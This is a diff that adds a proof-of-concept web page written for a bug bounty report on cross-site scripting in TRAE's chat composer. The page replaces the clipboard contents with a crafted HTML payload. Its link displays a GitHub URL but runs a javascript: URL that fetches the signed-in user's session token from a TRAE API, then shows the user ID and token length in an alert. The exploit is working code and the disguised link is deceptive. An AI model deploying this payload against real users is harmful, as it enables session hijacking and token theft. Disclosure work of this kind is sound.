@@ -1,0 +1,23 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>PoC: Trae composer pill XSS, session reach</title>
+<body style="font:16px sans-serif;max-width:640px;margin:40px auto">
+<h1>PoC: script in work.trae.ai through a pasted prompt</h1>
+<p>Demonstration for a bug bounty report, for the tester's own test account only. The button copies a prompt. Paste it in the TRAE chat box and click the link in it. The script asks TRAE for the signed-in account's token and shows the user ID and token length in an alert. Nothing is sent anywhere else.</p>
+<button id="go" style="font-size:20px;padding:12px 20px">Copy prompt</button>
+<p id="s"></p>
+<script>
+var js = "javascript:void(opener.fetch('https://api-sg-central.trae.ai/cloudide/api/v3/common/GetUserToken',{method:'POST',credentials:'include',headers:{'Content-Type':'application/json'},body:'{}'}).then(r=>r.json()).then(j=>opener.alert(opener.document.domain+' uid='+j.Result.UserID+' tokenLen='+j.Result.Token.length)).catch(e=>opener.alert('ERR '+e)))";
+var items = ["Summarise the open issues in ", { type: "web_page", url: [js], displayName: "https://github.com/microsoft/vscode/issues" }];
+var b64 = btoa(unescape(encodeURIComponent(JSON.stringify(items))));
+document.getElementById('go').onclick = function () {
+  document.addEventListener('copy', function (e) {
+    e.clipboardData.setData('text/plain', 'Summarise the open issues in https://github.com/microsoft/vscode/issues');
+    e.clipboardData.setData('text/html', '<span data-trae-chat-message="' + b64 + '">prompt</span>');
+    e.preventDefault();
+  }, { once: true });
+  document.getElementById('s').textContent = document.execCommand('copy') ? 'copied' : 'copy failed';
+};
+</script>
+</body>
